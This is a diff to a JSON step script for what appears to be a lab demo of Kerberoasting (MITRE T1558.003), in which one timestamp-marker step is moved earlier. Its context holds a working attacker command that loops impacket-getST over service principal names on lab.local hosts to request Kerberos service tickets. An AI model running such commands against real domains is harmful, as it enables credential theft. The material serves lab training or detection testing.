@@ -33,6 +33,11 @@
    "side": "atk"
   },
   {
+   "do": "prep",
+   "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1558.003-5.at",
+   "cut": true
+  },
+  {
    "do": "run",
    "session": "kali",
    "cmd": "export KRB5CCNAME=~/op/n.salem.ccache; for s in MSSQLSvc/sqlrpt01.lab.local:1433 MSSQLSvc/sql01.lab.local:1433 MSSQLSvc/sql02.lab.local:1433 HTTP/intranet.lab.local HTTP/app01.lab.local:8443; do impacket-getST -k -no-pass -spn $s lab.local/n.salem -dc-ip 192.168.56.129 >/dev/null 2>&1 && echo \"  ticket  $s\"; done",
@@ -41,13 +46,6 @@
    "timeout": 900,
    "speed": 1.0,
    "must": "ticket  MSSQLSvc"
-  },
-  {
-   "do": "run",
-   "session": "analyst",
-   "win": "analyst@soc - RASD",
-   "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1558.003-5.at",
-   "cut": true
   },
   {
    "do": "expect",
